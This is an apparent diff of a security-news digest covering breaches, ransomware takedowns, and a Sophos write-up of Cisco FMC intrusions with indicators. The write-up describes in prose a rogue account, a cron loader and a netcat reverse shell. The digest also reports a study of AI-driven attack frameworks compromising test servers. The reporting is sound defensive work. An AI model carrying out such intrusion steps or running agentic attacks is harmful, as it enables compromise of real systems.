 ### [RU: Moscow film school suspends instructor after hackers expose sexual harassment allegations](https://databreaches.net/2026/12/14/ru-moscow-film-school-suspends-instructor-after-hackers-expose-sexual-harassment-allegations/)
 2026-12-15 · Databreaches.net
@@ -888,6 +2718,184 @@ Evidence: press · 2 sources · excerpt only
 > Carlos Robles reports: Barnes & Noble has warned customers that their personal information and order details were exposed in a data breach at a third-party service provider
 
 Carlos Robles reports: Barnes & Noble has warned customers that their personal information and order details were exposed in a data breach at a third-party service provider. The company said customers could receive fraudulent emails or text messages referencing their orders. In a notice to customers on Monday, Barnes & Noble said it had been...
+
+### [Additional details on Cisco FMC attacks delivering Cyclops Blink](https://www.sophos.com/en-us/blog/additional-details-on-cisco-fmc-attacks-delivering-cyclops-blink)
+2026-12-15 · Sophos Blogs · Sophos
+Evidence: first-party · single source · full text
+
+> Campaign and malware details Several weeks after the March 3 disclosure of a critical vulnerability (CVE-2026-20079) that impacts Cisco FMC devices, Sophos detected malicious...
+
+In a 2026 campaign, threat actors compromised internet-facing Cisco Firewall Management Center (FMC) devices and deployed open-source tunneling software and a sophisticated implant to the devices. Counter Threat Unit™ (CTU) analysis of the implant samples revealed significant code overlap with the Cyclops Blink malware that is likely associated with the Russia-based IRON VIKING threat group (also known as Sandworm and Seashell Blizzard). CTU™ researchers assess with high confidence that the implants are a Cyclops Blink variant that is compiled for x86-64 Linux systems and enhanced with additional intelligence-gathering capabilities.
+
+Campaign and malware details
+
+Several weeks after the March 3 disclosure of a critical vulnerability (CVE-2026-20079) that impacts Cisco FMC devices, Sophos detected malicious command-line activity originating from IP address 89[.]34[.]96[.]56. Analysis of the activity led to a compromised FMC device on which an attacker had issued shell commands that explored account details in the /etc/passwd and /etc/shadow files, gathered host information via ‘uname -a’, listed various directory contents, and added a new account named ‘ciscoSupport’. After setting a custom password for the new account, the threat actor logged into the account using the ‘su’ command, listed the contents of /tmp, and then changed the permissions of a file downloaded from 89[.]34[.]96[.]56 so that it was executable. Network telemetry showed hourly connections from the FMC device to that IP address on ports 43856 and 49172.
+
+Sophos researchers analyzed the file (timezone_check) and identified it as an updated Cyclops Blink variant. The stealthy backdoor was first documented by the UK National Cyber Security Centre (NCSC) in 2022 and linked to Russian military intelligence. The 2026 sample contained command and control (C2) configuration parameters that matched the beaconing that CTU researchers observed in telemetry.
+
+Evidence indicated that other threat actors obtained access to the compromised FMC devices. However, a direct link to the Cyclops Blink activity was difficult to establish based on available logs. For example, threat actors used Wget to download a copy of the open-source Chisel tunneling tool (chisel_1.11.5_linux_amd64) from 91[.]214[.]78[.]118:8000 to one FMC device. Subsequent connections between the device and the remote server via ports 443 and 22 indicated an active tunnel. It is unclear if the Cyclops Blink implant was used to initiate the Chisel download and execution.
+
+The attackers then conducted internal discovery by probing internal Active Directory accounts then moved laterally into critical domain infrastructure via multiple administrative accounts the threat actors had likely compromised. Network telemetry did not indicate if Cyclops Blink or Chisel enabled the post-compromise activity, so it is possible the threat actors used alternative backdoor access channels. However, the use of compromised FMC devices to gather intelligence is consistent with the design of the 2026 Cyclops Blink variant.
+
+In a separate incident, CTU researchers identified another Cyclops Blink implant on a compromised Cisco FMC device. The sample shared the same functionality and embedded C2 configuration as the other 2026 sample. In this incident, the threat actor probed the Cisco FMC from the observed Cyclops Blink C2 address in reconnaissance activity that started mid-May. In early June, the implant was installed and began beaconing to its C2 server.
+
+Multiple crontab-based backdoor and persistence mechanisms were identified on the compromised Cisco FMC appliances exploited in this campaign. However, CTU researchers were unable to establish a clear relationship between these mechanisms and the Cyclops Blink implant. One crontab entry is a bash script that decrypts and executes a Base64-encoded blob that checks for the presence of a running process named ‘defunct’. If the process is not found, the script sets a few environment variables before running the ‘defunct’ binary located in the /usr/bin directory (see Figure 1). CTU analysis determined that ‘defunct’ is a copy of the open-source Global Socket (gsocket) networking toolkit, and a related ‘defunct.dat’ file is its associated secrets file.
+
+Figure 1: Gsocket binary (defunct) launched via Cisco FMC’s crontab
+
+Third-party reporting from August 2024 and July 2025 describe cryptominer campaigns that executed a similarly structured crontab entry using a gsocket binary with the same name. Cisco researchers observed the same crontab script and binary in a March 2026 campaign that dropped XMRig malware on compromised Cisco Catalyst SD-WAN devices. However, there was no evidence of cryptomining activity in the incidents analyzed by CTU researchers.
+
+A second crontab entry runs a shell script (/usr/local/bin/start-gost.sh) that modifies the local firewall and starts a SOCKS5 tunnel by using a copy of the open-source GO Simple Tunnel (gost) tunneling tool (see Figure 2).
+
+Figure 2: Contents of the start-gost.sh shell script executed via cron
+
+A third crontab entry establishes and maintains a netcat named pipe reverse shell with the external host 89[.]44[.]80[.]7 (see Figure 3). This tunneling technique uses native Unix utilities and leaves a minimal footprint on disk.
+
+Figure 3: Netcat named pipe reverse shell started from cron
+
+The third entry closely resembles a persistence mechanism described in a September 2026 Cisco Talos report. The report details abuse of two vulnerabilities impacting Cisco’s Secure FMC software (CVE-2026-20079 and CVE-2026-20316) in three separate activity clusters linked to state and cybercriminal threat actors. Cisco attributes two artifacts — a Cyclops Blink variant that communicated with C2 server 89[.]34[.]96[.]56, and a netcat named pipe reverse shell connected to 91[.]214[.]78[.]118 — to a cluster named UAT-11823. However, the evidence observed by CTU researchers does not support this connection, and they associate these artifacts with two separate clusters.
+
+A mix of Russian Cyclops Blink malware and ecrime-linked backdoors appeared on multiple compromised Cisco FMC devices in April and May 2026, weeks after vendor disclosure. These examples highlight the recurring pattern of rapid exploit development, targeting, and device compromise. The threat actors may choose to leverage that access for additional gain (e.g., monetizing CPU processing cycles, deploying ransomware, or stealing sensitive information).
+
+Recommendations
+
+Organizations should identify and patch Cisco FMC devices vulnerable to CVE-2026-20079 and CVE-2026-20316 as appropriate. Security teams should investigate potentially compromised FMC devices by reviewing available logs for signs of network reconnaissance or lateral movement originating from the device.
+
+Countermeasures and indicators
+
+The following Sophos countermeasure relates to this threat:
+
+Linux/Agnt-JG
+
+The threat indicators in Table 1 can be used to detect activity related to this threat. Note that IP addresses can be reallocated. The IP addresses may contain malicious content, so consider the risks before opening them in a browser.
+
+Indicator
+
+Type
+
+Context
+
+89[.]34[.]96[.]56
+
+IP address
+
+Cyclops Blink C2 server linked to Cisco FMC exploitation campaign
+
+91[.]214[.]78[.]118
+
+IP address
+
+Chisel C2 server linked to Cisco FMC exploitation campaign
+
+89[.] 44[.]80[.]7
+
+IP address
+
+Netcat named pipe reverse shell server linked to Cisco FMC exploitation campaign
+
+d94f75a70b5cabaf786ac57177ed841732e62bdcc9a29e06e5b41d9be567bcfa
+
+SHA256 hash
+
+gsocket binary (‘defunct’) linked to Cisco FMC exploitation campaign
+
+18821dbb53892d6faa14b1f063517a0302057290
+
+SHA1 hash
+
+gsocket binary (‘defunct’) linked to Cisco FMC exploitation campaign
+
+d75cb9920d1d3d280518ddccfe4789d2
+
+MD5 hash
+
+gsocket binary (‘defunct’) linked to Cisco FMC exploitation campaign
+
+Table 1: Indicators for this threat
+
+### [How AI Complicates Pattern-Based Detection](https://www.recordedfuture.com/blog/ai-attack-tools-pattern-based-detection)
+2026-12-15 · Recorded Future · Recorded Future
+Evidence: first-party · single source · full text
+
+> How Defenders Track AI Attack Tools Today Traditional detections written for conventional hacking tools describe how that tool behaves: which steps it took, the order of...
+
+How Defenders Track AI Attack Tools Today
+
+Traditional detections written for conventional hacking tools describe how that tool behaves: which steps it took, the order of operations, and the means by which it did so. Defenders call these tactics, techniques, and procedures (TTPs), and they are the standard way of describing how an attacker or malicious tool operates.
+
+While defenders rely on the predictability of traditional attack tools and human behaviors, as attack tools behave the same way every time and human attackers tend to repeat their habits, AI-driven ("agentic") attack tools may not be so predictable, even when the techniques themselves are familiar. During the October 2026 attacks on South Korean banks, TAG-217 used ARTEX to explore multiple targets and attack paths. The case also shows that broader capability does not imply careful execution: exposed files in TAG-217’s infrastructure helped Insikt Group reconstruct its preparations.
+
+To help close that gap, Insikt Group ran repeated tests in a simulated environment to see whether an agentic offensive framework produces consistent patterns defenders can detect.
+
+Each run used ScopeWeaver, an open-source fork of ARTEX, against identical deliberately vulnerable servers. While ScopeWeaver is a legitimate product, built to help organizations test their own defenses through controlled penetration testing, tools like this can easily be misused. Insikt Group has observed several of them hosted on networks known for high levels of confirmed malicious activity, which suggests attackers are already putting them to use. Insikt Group analysts ran ScopeWeaver in an isolated environment against a deliberately vulnerable system, logging every action taken by the agentic offensive framework (AOF). (An action is a single step in which the AOF actually performs an operation on the attack machine or the target, such as running a command, fetching a web page, or editing a file, as opposed to steps in which it only waits, reads earlier output, or updates its own notes and plans.)
+
+Leaving the attack tooling and target the same, four AI models (deepseek-v4.1-flash, glm-5.3, kimi-k3.1-pro, and qwen3.8-max) were selected to drive the AOF for five independent runs each, for a total of twenty runs.
+
+Figure 1: Test setup for comparing four AI models, each running ScopeWeaver five times against identical vulnerable servers (Source: Recorded Future)
+
+These are the early results from a larger, ongoing study. As things stand, Insikt Group has tested one framework against the same target system. Every action the tool took was mapped to a known attack technique, and our analysts reviewed each full attack sequence from start to finish. As this research progresses, we plan to release additional findings based on new frameworks, models, and target systems.
+
+Same Tool, Many Attack Paths
+
+So what's the headline finding? No two runs used the same combination of techniques. On average, any two runs had only about half of their techniques in common (56.5%). This variation happened under tightly controlled conditions. The framework, the target, and the lab setup were the same every time. The only thing that changed was the AI model behind the tool, which was run in parallel against copies of the same target.
+
+A likely explanation for this is how AOFs and other AI attack tools work. AOFs leverage AI models to choose the next step from what it has just seen through its context window, and the same input doesn’t guarantee the same output every time.
+
+Because of this, the tool was highly effective. In sixteen of twenty runs, it took full control of the target system. It got there in two different ways, through two different exposed services. In seven runs, a flaw in one service gave the AOF full control in a single step. In the other nine runs, a flaw in the other service gave it a limited web server account, and the AOF then used a second flaw to raise its system privileges. Of the four runs that fell short, three never got in at all, and one got in but never gained full control.
+
+Figure 2: Time spent at each stage across twenty ScopeWeaver runs, by AI model (Source: Recorded Future)
+
+Each AI model did not settle on a single route, indicating that the variability is not due to the use of different models to power the AOF. Driven by glm-5.3, the framework took a single-stage approach in a single run, achieving full control in just over three minutes. On another run using the same model, it took the two-stage route and needed almost twenty minutes to complete.
+
+Using the same model also had limited impact on the predictability of techniques used. Two runs driven by the same model shared 57% of their techniques on average, against 55.9% for two runs driven by different models. However, all four models drew largely on the same pool of techniques, and on average, a run used twelve of the twenty recorded techniques. The sample size at this time is too small to rule out habits or to identify patterns that detect the models behind an attack.
+
+The amount of effort also varied widely. One run took full control in just fifteen actions. Another took 748 actions and never got there. Even so, every model succeeded more often than it failed: each took full control in at least three of its five runs. Insikt Group refers to this as TTP sprawl: the same tool, aimed at the same target, uses a different mix of attack techniques every single time it runs.
+
+However, the sprawl has limits, and those limits give defenders something to work with. Three interesting techniques showed up in every single run we did. The tool always scanned the target for open entry points, identified the services running behind them, and prepared code to exploit them. In nineteen of the twenty runs, the AOF attempted to break in the same way: by exploiting a flaw in the service exposed to the internet.
+
+After that common starting point, the runs spread out. All seventeen that got in checked which account they held and what kind of machine it was. Thirteen read the system’s password records. Ten copied a second exploit onto the target, and six probed the target’s website for unlisted pages.
+
+Figure 3: Initial access routes and frequency of actions across twenty ScopeWeaver runs (Source: Recorded Future)
+
+Nothing the tool did was new. It exploited long-known flaws using standard penetration testing tools, and every technique it used has already been documented in public reports. What changed from run to run was the order and combination of the steps taken, not the steps themselves. The actual individual building blocks of the attack remained familiar.
+
+Figure 4: Observed attack techniques across twenty ScopeWeaver runs, by tactic (Source: Recorded Future)
+
+Outlook: Attack Sequences May Not Repeat
+
+AOFs are changing how attacks are carried out, even when the underlying techniques are familiar. Our early testing suggests the biggest shift is how quickly and how widely attackers can put those techniques to work.
+
+As more attackers adopt AI tools, attacks are going to become harder to predict. A specific attack sequence observed once may not recur even when drawn from a familiar pool of TTPs.
+
+Based on our early testing, Insikt Group assesses that agentic attack tools can enable people with little or no hacking experience to carry out attacks that appear to be the work of highly skilled professionals.
+
+The techniques we observed are the same ones experienced penetration testers and threat actors already deploy. The real advantage agentic offensive frameworks (AOFs) offer is speed and scale. AOFs can perform skilled work faster and across more targets than any human can.
+
+For defenders, a detailed record of how the last intrusion unfolded may say less about the next one, even when the same tool is behind it. Reports that trace a single attack step by step, and detection rules written to match that exact sequence, will go out of date faster.
+
+What Defenders Can Do
+
+Traditional security practices remain the strongest defense against AOFs. These tools rarely invent new attacks; they use familiar techniques faster and at greater scale. Keeping internet-facing systems hardened and patched, as well as maintaining layers of protection, still matters.
+
+Insikt Group assesses that defenses anchored in recurring tactics and techniques may hold up better than detections designed for a single-procedure attack chain. It is important to note that no detection was tested in these runs, so this judgment is drawn from variations in TTPs.
+
+Reduce the attack surfaces AOFs depend on: Nearly every run targeted the same kind of vulnerability, a long-known flaw in an exposed service. Reducing the number of exposed services and fixing known flaws in the ones that must stay exposed removes the starting point that nineteen of the twenty runs tried to use, regardless of the path they took afterward.
+
+Detect techniques by attack category: The order of attacks may change, but the attacker's actions remain recognizable. Across these runs, probing for services, attempts to exploit them, a service account that starts running commands, a search of the system for information, and a jump in privileges appeared in different combinations. Detections built on categories like these are meant to fire regardless of the order of steps in the attack.
+
+AI attack tools have thinned the margin for weaknesses in defenders' environments. Any known weakness can now be found and exploited faster, and at greater scale, than security teams can respond to manually.
+
+Security leaders should ask two questions:
+
+Which of our internet-facing systems could an attacker get into, and who is responsible for fixing them?
+
+If an attacker took a different route to the same system, which of our alerts would still go off?
+
+Figure 5: Timing of exploit attempts, initial access, and full control during the first twelve minutes of twenty ScopeWeaver runs (Source: Recorded Future)
+
+Agentic offensive frameworks like ARTEX AI can select and execute attack steps with limited human oversight, and their infrastructure and tactics change from one run to the next. Their infrastructure shifts quickly, and no two runs look the same, which makes them hard to track. Join Recorded Future's Insikt Group for a look at how these tools work, what a controlled test revealed, and what it means for defenders.
+
+Register for the Insikt Group Briefing →
 
 ### [Deloitte data breach exposes US employee payroll records](https://news.google.com/rss/articles/CBMiiwFBVV95cUxPOXlSUlRqU2tyczBYeVBVazFhODc4ODN1Y1RvSVhNYjZpMWVJX1NHeXN1YWVpUTdsMnYwWkJsTXpFVjVaZWowc0JKd2VkWWpGVE1Gb3hnSDg5MFBEVnJrby1UMUZGel91cWYwSXFpSDdBdzc0QmVhNFhfaDNRb2FWNmNPcWNoY25vb2dJ?oc=5)
 2026-12-14 · Google News: Deloitte · Deloitte
@@ -3205,68 +5213,6 @@ Malwarebytes Scam Guard helps you analyze suspicious links, texts, and screensho
 
 Available with Malwarebytes Premium Security for all your devices, and in the Malwarebytes app for iOS and Android.
 
-### [Police disrupt over 300 servers and domains used by Akira ransomware](https://www.helpnetsecurity.com/2026/12/14/akira-ransomware-takedown-europol/)
-2026-12-14 · Help Net Security
-Evidence: press · 4 sources · full text
-
-> Akira, a ransomware group linked to thousands of attacks on businesses, schools, healthcare organizations and government bodies, has been targeted in its first broadly...
-
-Akira, a ransomware group linked to thousands of attacks on businesses, schools, healthcare organizations and government bodies, has been targeted in its first broadly coordinated police action, Europol announced on Monday.
-
-Seizure notice (Source: Europol)
-
-The 9 December operation seized or disrupted over 300 servers and domains and led to the arrest in Romania of a suspect who allegedly provided bulletproof hosting to Akira and other cybercrime groups.
-
-Bulletproof hosting services keep criminal servers online and ignore abuse complaints. Much of Akira’s infrastructure was rented through a public-facing front, and Europol believes, based on the evidence, that the arrested suspect “likely built” it.
-
-Investigators also made forensic copies of upwards of 750 servers, seized in excess of €3 million in cryptocurrency and fiat currency and recovered logs, wallets and communications as evidence, while authorities sent out more than 600 abuse notifications and Germany alone notified 1,650-plus victims.
-
-“Active since March 2023, the ‘Akira’ ransomware group has extorted an estimated EUR 355 million globally, with about EUR 224 million in ransom proceeds since September 2025. Law enforcement has identified over 12 000 businesses worldwide who have fallen victim of this ransomware group,” Europol stated.
-
-Akira hires and vets its members and gives them specific roles. Alongside the developers and intrusion specialists, the group keeps a team of negotiators who “use psychological pressure and social engineering to maximise ransom demands based on a victim’s financial capacity as well as the perceived value of stolen data,” according to the agency.
-
-The group is likely based in Russia, Europol says, and fewer than 20% of its victims report the attacks to police, often leaving out ransom details. The agency also notes that Akira “has also used other brands like ‘Royal’.”
-
-“The investigations have successfully mapped a significant portion of the criminal IT infrastructure and cryptocurrency flows tied to the ‘Akira’ operation,” the agency said, adding that key actors have been identified.
-
-Royal, BlackSuit, Chaos
-
-Royal also comes up in a separate case in Germany, where police have disrupted the Chaos ransomware gang for the second time. Investigators in Lower Saxony tie Chaos to the crew behind Royal and BlackSuit, whose servers and domains they took offline in July 2025.
-
-That takedown left the gang’s Chaos operation running. The brand had first appeared in February or March 2025, and the state’s police and its Central Cybercrime Unit (ZCN) wrote in a joint statement that the infrastructure behind it “was already known to investigators and was being monitored.”
-
-“Anyone who thinks they can simply carry on under a new name after a takedown underestimates our investigators,” said Thorsten Massinger, president of the Lower Saxony State Criminal Police Office (LKA). “We did not lose sight of the group after ‘BlackSuit’, and we have now taken away its infrastructure as ‘Chaos’ as well.”
-
-Officers took over the onion domains (addresses that work only on the Tor anonymity network) where the gang ran its leak and extortion sites, and visitors get a law enforcement seizure banner instead.
-
-German authorities attribute more than 670 victims and an estimated $370 million in damage to the group. In Ukraine, police running their own investigation searched 70 locations and arrested four suspects aged between 24 and 34.
-
-Massinger asked companies hit by ransomware to go to the police. “Every report helps us uncover networks like this,” he said.
-
-A Moroccan arrest over New Zealand patient data
-
-In another ransomware case, Moroccan authorities have arrested a suspected operator of KAZU, the group that claimed the December 2025 attack on ManageMyHealth (MMH). The breach affected about 100,000 current and former patients, and KAZU demanded about NZ$111,000 while threatening to publish their stolen health information.
-
-New Zealand Police, which announced the arrest, tie KAZU to at least 42 victims worldwide over the past 12 months and say the seized infrastructure and digital evidence may help identify others linked to the group.
-
-“This arrest sends a clear message that cybercriminals cannot hide behind keyboards, fake identities or international borders,” said Detective Inspector Stuart Mills of the NZ Police National Criminal Investigations Group. He acknowledged that it “won’t undo any harm caused” to the patients whose data was taken.
-
-### [International Operation Dystopia hits moonservice, ransomware group Akira’s hosting provider](https://databreaches.net/2026/12/14/international-operation-dystopia-hits-moonservice-ransomware-group-akiras-hosting-provider/)
-2026-12-14 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> The following is a machine translation of a press release by the Dutch Politie: The Dutch Police, in close cooperation with Europol and investigative services from 12 countries,...
-
-The following is a machine translation of a press release by the Dutch Politie: The Dutch Police, in close cooperation with Europol and investigative services from 12 countries, have dealt a significant blow to the international ransomware group Akira. The Zeeland-West-Brabant Cybercrime Team took down the bulletproof hosting provider m00nservice, which utilizes Dutch digital infrastructure....
-
-### [Avant breach exposes identity data on nearly 11 million people](https://databreaches.net/2026/12/14/avant-breach-exposes-identity-data-on-nearly-11-million-people/)
-2026-12-14 · Databreaches.net
-Evidence: press · 4 sources · excerpt only
-
-> Anthony Kimery reports on another breach claimed by n0n: A data breach at U
-
-Anthony Kimery reports on another breach claimed by n0n: A data breach at U.S. financial technology company Avant has exposed the personal information of nearly 11 million people, including Social Security numbers, government-issued identification numbers and banking information after an unauthorized third party gained access to company-held data using a vendor’s credentials. Avant says unauthorized...
-
 ### [Microsoft's NemesIIS nightmare deepens as ransomware crews pile in](https://www.theregister.com/cyber-crime/2026/12/14/microsofts-nemesiis-nightmare-deepens-as-ransomware-crews-pile-in/5316408)
 2026-12-14 · The Register Security
 Evidence: press · 36 sources · full text
@@ -4039,14 +5985,6 @@ Another is not-for-profit Catholic private health service Cabrini Health, which 
 
 While core patient records had not been accessed, some information related to the administrative management of patient health information was affected, the provider said.
 
-### [SinCity Hosting breach update: Unsubstantiated claims and a disputed accusation](https://databreaches.net/2026/12/14/sincity-hosting-breach-update-unsubstantiated-claims-and-a-disputed-accusation/)
-2026-12-14 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> As DataBreaches previously reported, on December 6, the owner of SinCityHosting LLC announced that the firm had been hit by a cyberattack
-
-As DataBreaches previously reported, on December 6, the owner of SinCityHosting LLC announced that the firm had been hit by a cyberattack. Posting under the moniker “Don Corleone,” the owner wrote, in part: “Following an attack, several of our accounts were compromised, and a keylogger was discovered on one of our systems. The issue has been...
-
 ### [Official Zotero MCP Server Release Hijacked to Deliver Malware for Windows and macOS](https://thehackernews.com/2026/12/official-zotero-mcp-server-release.html)
 2026-12-14 · The Hacker News
 Evidence: press · single source · full text
@@ -4096,48 +6034,6 @@ main
 It's unclear how the attacker obtained the ability to push commits and tags as the maintainer. It's also not known what the AppleScript code served by the server is, or what the final implant does.
 
 Users who have downloaded the affected MCP server are advised to revert to a safe version, block known network indicators, and rotate every possible secret the machine could reach from a clean device.
-
-### [Social Security Administration Cuts Off Some Computer Connections From States Amid Cyberattacks](https://www.securityweek.com/social-security-administration-cuts-off-some-computer-connections-from-states-amid-cyberattacks/)
-2026-12-14 · SecurityWeek
-Evidence: press · single source · full text
-
-> Wes Moore became the first to declare a state of emergency amid the attacks; he also said Maryland National Guard cybersecurity specialists would be mobilized
-
-The Social Security Administration has cut off computer connections from state unemployment insurance programs in an apparent attempt to protect its huge trove of data from also being affected by cyberattacks that have impacted state computer systems this month.
-
-The decision could make it harder for some people who are out of work — especially those making new claims — to get benefits. But the exact impact depends on how states use the federal information and what adjustments they could make now. States did not lay out their intentions on Saturday.
-
-A spokesperson for the SSA, which holds data about everyone with a Social Security number and maintains the U.S.’s main database of deaths, said in an email Saturday that it is looking for ways to restore access for state systems that have not been hit in the wave of attacks or that have been “confirmed secure.”
-
-“To safeguard Americans’ data and agency systems, SSA took preventative action, temporarily suspending connections with state unemployment insurance systems to ensure that no cyber incident can penetrate beyond its origination,” the spokesperson said.
-
-The agency did not respond to emailed follow-up questions about how long that might take — or what it would mean for state benefits. The National Association of State Workforce Agencies, an organization for state agencies that run unemployment, also did not respond to emails seeking comment on Saturday. The Associated Press reached out to more than 20 states on Saturday but did not get responses to questions about the SSA move.
-
-Michele Evermore, a former U.S. Department of Labor official who is now a senior policy fellow at the National Employment Law Project, said the impact of the decision will vary by state.
-
-Advertisement. Scroll to continue reading.
-
-She said it is most likely to keep states from verifying new unemployment claims and less likely to impact payment of continuing claims. There have been an average of about 192,000 new claims a week lately, and nearly 1.7 million continuing claims nationally.
-
-But even for new claims, she said, some states might be able to use other means to verify claimants’ information. More people could be affected if the connections remain down for an extended period.
-
-Evermore also said that the Social Security Administration’s action could underscore the scale of the cyberattacks.
-
-“If the SSA thinks that they’re somehow going to get contaminated by touching these systems, the hack must have been pretty enormous,” she said.
-
-Since Dec. 4, several state government systems have sustained attacks, which experts believed used artificial intelligence tools to allow the attackers to move faster and in more places.
-
-More than a dozen states this week told The Associated Press that at least one of its computer portals had recently been impacted. Experts believe the number is higher than that.
-
-The federal government has opened a criminal investigation.
-
-Congress and the Trump administration have cut federal funding for state and local governments to combat cyberattacks in recent years.
-
-Besides unemployment insurance programs, some state payment operations and health insurance exchanges were struck.
-
-On Friday, President Donald Trump ordered a federal cybersecurity review and directed his administration to require states to follow certain security protocols to continue receiving some grants. Meanwhile, Maryland Gov. Wes Moore became the first to declare a state of emergency amid the attacks; he also said Maryland National Guard cybersecurity specialists would be mobilized.
-
-The unemployment systems remained offline in at least four states — Kansas, Maryland, Missouri, Texas — as of Saturday afternoon. Some that had been down, including those in New Jersey and Wisconsin, have returned to service.
 
 ### [UK nuclear fusion agency pulls plug on Microsoft services after cyberattack](https://www.theregister.com/cyber-crime/2026/12/14/uk-nuclear-fusion-agency-pulls-plug-on-microsoft-services-after-cyberattack/5316366)
 2026-12-14 · The Register Security
@@ -4192,60 +6088,6 @@ Using stolen credentials, the attackers moved across internal servers, including
 Nick Tausek, lead security automation architect at Swimlane, believes Plume Castle’s ability to stay inside networks for months is as consequential as the malware itself.
 
 “AI can help security operations teams compare weeks of gateway logs with activity on internal servers,” he recommended. A request from the gateway might look routine in isolation. The same gateway suddenly reaching servers it rarely talks to gives an analyst a specific lead to investigate.” Mandiant specifically identified Plume Castle as the actor behind the zero-day exploitation of a Microsoft SharePoint authentication bypass flaw (CVE-2026-56164) in May 2026. The fix for the flaw came later in July.
-
-### [MedCom Solutions Data Breach Affects 500,000 People](https://www.securityweek.com/medcom-solutions-data-breach-affects-500000-people/)
-2026-12-14 · SecurityWeek
-Evidence: press · single source · full text
-
-> An investigation found that threat actors had exfiltrated files from compromised servers between September 18 and 22, 2025, but the review of stolen files was only completed in...
-
-Healthcare software and services provider MedCom Solutions has notified the US Department of Health and Human Services (HHS) that a data breach discovered last year affects more than 500,000 people.
-
-Pennsylvania-based MedCom provides charge capture tools and services to hospitals, health systems and ambulatory surgery centers, and also offers surgical charge services and payment and denial analytics.
-
-The breach, identified in September 2025, involved MedCom servers hosted by Expedient Data Center (operated by Continental Broadband Pennsylvania), a managed services provider MedCom had worked with. MedCom noted that its own network was not breached.
-
-An investigation found that threat actors had exfiltrated files from compromised servers between September 18 and 22, 2025, but the review of stolen files was only completed in August 2026 and notifications to healthcare providers started going out in mid-September.
-
-The stolen files contained protected health information that MedCom handled for healthcare provider clients. MedCom is notifying affected people for some of those providers but hasn’t named any of them.
-
-Iowa’s Spencer Hospital and Georgia’s Phoebe Putney Health System have confirmed that their patients were affected.
-
-Advertisement. Scroll to continue reading.
-
-Stolen information may include names, dates of birth, Social Security numbers, health insurance details, patient account and medical record numbers, medical information, and providers’ names and locations.
-
-MedCom disclosed the incident in mid-November, but the HHS data breach portal was only updated in recent days to reveal that 503,779 individuals are impacted.
-
-No known cybercrime group appears to have taken credit for the attack.
-
-### [Deloitte Notifies US Employees of Payroll Data Breach](https://www.securityweek.com/deloitte-notifies-us-employees-of-payroll-data-breach/)
-2026-12-14 · SecurityWeek · Deloitte
-Evidence: press · single source · full text
-
-> The company says it immediately blocked the hackers’ access, notified law enforcement, and launched an investigation with support from external cybersecurity experts
-
-Professional services giant Deloitte is notifying employees in the US that their personal information might have been compromised in a data breach.
-
-The incident was identified on September 21 and involved unauthorized access to “internal data relating to personnel payroll records”, the company says in a notification letter (PDF) to the impacted individuals, a copy of which was submitted to the California Attorney General’s Office.
-
-The company says it immediately blocked the hackers’ access, notified law enforcement, and launched an investigation with support from external cybersecurity experts.
-
-According to Deloitte, its investigation determined on November 12 that the attackers may have compromised personal and financial information. No client data or client systems were affected by the attack.
-
-The potentially affected data includes names, Social Security numbers, dates of birth, financial account numbers, bank routing numbers, corporate credit card numbers (without expiration dates or security codes), and compensation information.
-
-The company is providing the potentially impacted individuals with 24 months of free credit monitoring and identity theft protection services, including identity restoration and up to $1 million in identity theft insurance. Deloitte says it has no evidence that the affected data was published publicly or misused.
-
-Advertisement. Scroll to continue reading.
-
-“Deloitte is committed to data protection. We regularly review our physical and electronic safeguards to protect personal information, and we will continue to take appropriate steps to safeguard personal information and our systems,” the company noted.
-
-According to Bloomberg, the incident only affects Deloitte employees in the US. The company emailed the employees on December 10, 80 days after the incident was discovered, and filed the sample consumer notification in California on December 11.
-
-It is unclear how the company was hacked, who was behind the attack, and how many individuals might have been affected.The Gentlemen ransomware group claimed to have hacked Deloitte in October, but it’s unclear whether the claim is related to the payroll data breach.
-
-SecurityWeek has emailed Deloitte for additional information on the incident and will update this article if the company responds.
 
 ### [Deloitte Notifies US Employees of Payroll Data Breach](https://news.google.com/rss/articles/CBMiiwFBVV95cUxOalB0SVFLZUZIbFpONmFCMklUdFVDbzVsc0JXbFk5ZW1tQnBLOEw1S1MzdWJiTUxkQy0xSjF1eWlPaHN5V2lfVkJwVk52N3BvOVc1bGh4OVlvd3VobjFfbHh6YXd4Y2lpZlRkN3RlZzJPcllQd0xUZXhxYUdQWGJUT0g0ZnNQMVRiY0k00gGQAUFVX3lxTE1fd2tSUW9CcTBYdUU4UlMyWnRoOXhmLWNKQ3JJUW03YW1idExUanBTdE40QTJOOXVQZXktYVFEdkh6TE9JdFh6ekt6MFpDN2tmNkw0T1pMeGJYUlM4ZUJVam12V2k5Nkp4TkNHNDYtYjQ4Q2tGR0k2U1hCaU0ySUdXc2poWjQ5ZXdnRlkxWGtnMA?oc=5)
 2026-12-14 · Google News: Deloitte · Deloitte
@@ -4346,44 +6188,6 @@ The post Building Your Cryptographic Bill of Materials: The First Step Toward PQ
 ### [Deloitte Suffers Cyberattack, Confirms Unauthorised Access to Employee Payroll Records](https://news.google.com/rss/articles/CBMivgFBVV95cUxNRGJTMGppblpnYm8zRzE3cDBNRGw4V3BQX0pJV01zVkEtcU14TldQd3B4ZUFPNzhsMmJ5d05TSW9rVU1pZkNKS0ljYTlibEhjakJ6V3Q1UEM4RVZDS2hPN2FndjlqUDNVX25RZWVuM3U0ME5WaDlqOG93ZGJJVFZUM2hCRXhfVVhwRV9JS3hmS1JlSm8xa2d5R01rNUQxQXJEUzFaa25XZmRyTF9DazRMNHF5M2xkWG5FLVZZNUpB?oc=5)
 2026-12-14 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
-
-### [British Leader Says Russia was Behind a Cyberattack on the UK Energy Sector in June](https://www.securityweek.com/british-leader-says-russia-was-behind-a-cyberattack-on-the-uk-energy-sector-in-june/)
-2026-12-14 · SecurityWeek
-Evidence: press · 2 sources · full text
-
-> The British government did not give details of the attack but said it had only a limited impact and did not threaten the energy supply
-
-Russia’s security service was behind a cyberattack on the U.K. energy sector in June, British Prime Minister Andy Burnham said Monday.
-
-Burnham said the U.K. is “almost certain” the FSB domestic security agency was responsible, calling it “the first Russian state-inspired attack on U.K. energy infrastructure.”
-
-Kremlin spokesman Dmitry Peskov dismissed the allegations as “absolutely groundless” and said Moscow “resolutely” rejects them.
-
-The British government did not give details of the attack but said it had only a limited impact and did not threaten the energy supply. Security Minister Dan Jarvis said it was against a “small-scale target in our energy sector.”
-
-The U.K. sanctioned FSB Center 16 on Monday in response. Sanctions typically involve asset freezes and travel bans.
-
